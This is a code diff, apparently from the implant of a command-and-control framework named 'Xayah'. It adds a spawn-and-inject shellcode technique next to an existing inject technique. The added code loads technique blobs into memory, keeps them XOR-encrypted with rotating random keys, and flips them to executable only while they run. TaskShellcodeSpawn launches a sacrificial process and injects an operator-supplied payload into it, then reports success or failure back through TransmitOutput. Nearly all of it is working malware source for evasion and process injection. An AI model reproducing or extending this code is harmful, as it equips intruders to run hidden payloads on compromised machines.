@@ -325,6 +325,50 @@ static XAYAH VOID ScUnloadInject( VOID )
     Instance->Shellcode.InjectLength = 0;
 }
 
+static XAYAH VOID ScUnloadSpawn( VOID )
+{
+    NAMESPACE_XAYAH
+    SIZE_T Sz = 0;
+    PVOID  Base;
+
+    if ( ! Instance->Shellcode.Spawn )
+        return;
+
+    Base = (PVOID)Instance->Shellcode.Spawn;
+    MemSet( Base, 0, Instance->Shellcode.SpawnLength );
+    Sz = 0;
+    SysNtFreeVirtualMemory( NtCurrentProcess(), &Base, &Sz, MEM_RELEASE );
+    Instance->Shellcode.Spawn       = NULL;
+    Instance->Shellcode.SpawnLength = 0;
+}
+
+static XAYAH VOID ScLoadTechniqueBlob(
+    PVOID *OutMem,
+    SIZE_T *OutLen,
+    UINT32 Key[ 4 ],
+    PVOID  Binary,
+    UINT32 BinLen
+) {
+    NAMESPACE_XAYAH
+    PVOID  Mem    = NULL;
+    SIZE_T Region = BinLen;
+    INT    i;
+
+    Region = BinLen;
+    if ( ! NT_SUCCESS( SysNtAllocateVirtualMemory(
+            NtCurrentProcess(), &Mem, 0, &Region,
+            MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE ) ) || ! Mem )
+        return;
+
+    MemCopy( Mem, Binary, BinLen );
+    for ( i = 0; i < 4; i++ )
+        Key[ i ] = ScRandom32();
+    ScXor( Mem, BinLen, Key );
+
+    *OutMem = Mem;
+    *OutLen = BinLen;
+}
+
 /* ------------------------------------------------------------------ */
 /* TASK_SHELLCODE_LOAD: load inject technique PIC (encrypted at rest) */
 /* ------------------------------------------------------------------ */
@@ -338,11 +382,12 @@ XAYAH VOID TaskShellcodeLoad( PXPARSER Parser )
     UINT32 BinLen    = 0;
     PVOID  Binary    = ParseBytes( Parser, &BinLen );
     PVOID  Mem       = NULL;
-    SIZE_T Region    = 0;
-    INT    i;
+    SIZE_T MemLen    = 0;
 
-    if ( Technique != XAYAH_SC_TECH_INJECT ) {
-        TransmitOutput( XAYAH_CB_ERROR, "shellcode-load: only inject supported", 37 );
+    if ( Technique != XAYAH_SC_TECH_INJECT &&
+         Technique != XAYAH_SC_TECH_SPAWN )
+    {
+        TransmitOutput( XAYAH_CB_ERROR, "shellcode-load: bad technique", 29 );
         return;
     }
     if ( Format != XAYAH_SC_FMT_BIN ) {
@@ -354,26 +399,30 @@ XAYAH VOID TaskShellcodeLoad( PXPARSER Parser )
         return;
     }
 
-    ScUnloadInject();
-
-    Region = BinLen;
-    if ( ! NT_SUCCESS( SysNtAllocateVirtualMemory(
-            NtCurrentProcess(), &Mem, 0, &Region,
-            MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE ) ) || ! Mem )
-    {
-        TransmitOutput( XAYAH_CB_ERROR, "shellcode-load: alloc failed", 28 );
+    if ( Technique == XAYAH_SC_TECH_INJECT ) {
+        ScUnloadInject();
+        ScLoadTechniqueBlob(
+            &Mem, &MemLen, Instance->Shellcode.InjectKey, Binary, BinLen );
+        if ( ! Mem ) {
+            TransmitOutput( XAYAH_CB_ERROR, "shellcode-load: alloc failed", 28 );
+            return;
+        }
+        Instance->Shellcode.Inject       = (PINJECT_TECH)Mem;
+        Instance->Shellcode.InjectLength = MemLen;
+        TransmitOutput( XAYAH_CB_GOOD, "shellcode-load: inject technique ready", 38 );
         return;
     }
 
-    MemCopy( Mem, Binary, BinLen );
-    for ( i = 0; i < 4; i++ )
-        Instance->Shellcode.Key[ i ] = ScRandom32();
-    ScXor( Mem, BinLen, Instance->Shellcode.Key );
-
-    Instance->Shellcode.Inject       = (PINJECT_TECH)Mem;
-    Instance->Shellcode.InjectLength = BinLen;
-
-    TransmitOutput( XAYAH_CB_GOOD, "shellcode-load: inject technique ready", 38 );
+    ScUnloadSpawn();
+    ScLoadTechniqueBlob(
+        &Mem, &MemLen, Instance->Shellcode.SpawnKey, Binary, BinLen );
+    if ( ! Mem ) {
+        TransmitOutput( XAYAH_CB_ERROR, "shellcode-load: alloc failed", 28 );
+        return;
+    }
+    Instance->Shellcode.Spawn       = (PSPAWN_TECH)Mem;
+    Instance->Shellcode.SpawnLength = MemLen;
+    TransmitOutput( XAYAH_CB_GOOD, "shellcode-load: spawn technique ready", 37 );
 }
 
 /* ------------------------------------------------------------------ */
@@ -414,7 +463,7 @@ XAYAH VOID TaskShellcodeInject( PXPARSER Parser )
         ProtBase = (PVOID)Instance->Shellcode.Inject;
         ProtSize = Instance->Shellcode.InjectLength;
 
-        ScXor( ProtBase, ProtSize, Instance->Shellcode.Key );
+        ScXor( ProtBase, ProtSize, Instance->Shellcode.InjectKey );
 
         if ( ! NT_SUCCESS( SysNtProtectVirtualMemory(
                 NtCurrentProcess(), &ProtBase, &ProtSize,
@@ -437,10 +486,10 @@ XAYAH VOID TaskShellcodeInject( PXPARSER Parser )
                 PAGE_READWRITE, &OldProt ) ) )
         {
             for ( i = 0; i < 4; i++ )
-                Instance->Shellcode.Key[ i ] = ScRandom32();
+                Instance->Shellcode.InjectKey[ i ] = ScRandom32();
             ScXor( (PVOID)Instance->Shellcode.Inject,
                    Instance->Shellcode.InjectLength,
-                   Instance->Shellcode.Key );
+                   Instance->Shellcode.InjectKey );
         }
         else
         {
@@ -460,6 +509,92 @@ XAYAH VOID TaskShellcodeInject( PXPARSER Parser )
 }
 
 /* ------------------------------------------------------------------ */
+/* TASK_SHELLCODE_SPAWN: spawn sacrificial process + inject           */
+/* ------------------------------------------------------------------ */
+
+XAYAH VOID TaskShellcodeSpawn( PXPARSER Parser )
+{
+    NAMESPACE_XAYAH
+
+    UINT32    Arch        = ParseInt32( Parser );
+    UINT32    SpawnLen    = 0;
+    PCHAR     SpawnTo     = (PCHAR)ParseBytes( Parser, &SpawnLen );
+    UINT32    PayLen      = 0;
+    PVOID     Payload     = ParseBytes( Parser, &PayLen );
+    UINT64    Offset      = ParseInt64( Parser );
+    UINT32    ArgLen      = 0;
+    PVOID     Argv        = ParseBytes( Parser, &ArgLen );
+    UINT32    Flags       = ParseInt32( Parser );
+    BOOL      x64         = ( Arch == XAYAH_SC_ARCH_X64 );
+    DWORD     Status      = 0;
+    ULONG     OldProt     = 0;
+    PVOID     ProtBase;
+    SIZE_T    ProtSize;
+    XSPAWN_API Api;
+    INT       i;
+
+    if ( ! Payload || PayLen == 0 ) {
+        TransmitOutput( XAYAH_CB_ERROR, "shellcode-spawn: empty payload", 30 );
+        return;
+    }
+    if ( Offset >= PayLen ) {
+        TransmitOutput( XAYAH_CB_ERROR, "shellcode-spawn: bad offset", 27 );
+        return;
+    }
+
+    if ( Instance->Shellcode.Spawn )
+    {
+        ProtBase = (PVOID)Instance->Shellcode.Spawn;
+        ProtSize = Instance->Shellcode.SpawnLength;
+
+        ScXor( ProtBase, ProtSize, Instance->Shellcode.SpawnKey );
+
+        if ( ! NT_SUCCESS( SysNtProtectVirtualMemory(
+                NtCurrentProcess(), &ProtBase, &ProtSize,
+                PAGE_EXECUTE_READ, &OldProt ) ) )
+        {
+            MemSet( (PVOID)Instance->Shellcode.Spawn, 0, Instance->Shellcode.SpawnLength );
+            ScUnloadSpawn();
+            TransmitOutput( XAYAH_CB_ERROR, "shellcode-spawn: technique protect failed", 41 );
+            return;
+        }
+
+        SpawnFillApi( &Api );
+        Status = Instance->Shellcode.Spawn(
+            &Api, SpawnTo, SpawnLen, x64,
+            Payload, PayLen, Offset, Argv, ArgLen, Flags );
+
+        ProtBase = (PVOID)Instance->Shellcode.Spawn;
+        ProtSize = Instance->Shellcode.SpawnLength;
+        if ( NT_SUCCESS( SysNtProtectVirtualMemory(
+                NtCurrentProcess(), &ProtBase, &ProtSize,
+                PAGE_READWRITE, &OldProt ) ) )
+        {
+            for ( i = 0; i < 4; i++ )
+                Instance->Shellcode.SpawnKey[ i ] = ScRandom32();
+            ScXor( (PVOID)Instance->Shellcode.Spawn,
+                   Instance->Shellcode.SpawnLength,
+                   Instance->Shellcode.SpawnKey );
+        }
+        else
+        {
+            ScUnloadSpawn();
+        }
+    }
+    else
+    {
+        Status = SpawnRemote(
+            SpawnTo, SpawnLen, x64,
+            Payload, PayLen, Offset, Argv, ArgLen, Flags );
+    }
+
+    if ( Status == 0 )
+        TransmitOutput( XAYAH_CB_GOOD, "shellcode-spawn: done", 21 );
+    else
+        TransmitOutput( XAYAH_CB_ERROR, "shellcode-spawn: failed", 23 );
+}
+
+/* ------------------------------------------------------------------ */
 /* TASK_EXIT: clean shutdown                                          */
 /* ------------------------------------------------------------------ */
 
@@ -468,6 +603,7 @@ XAYAH VOID TaskExit( PXPARSER Parser )
     NAMESPACE_XAYAH
 
     ScUnloadInject();
+    ScUnloadSpawn();
 
     /* Free session buffers */
     if ( Instance->Session.MetaData )
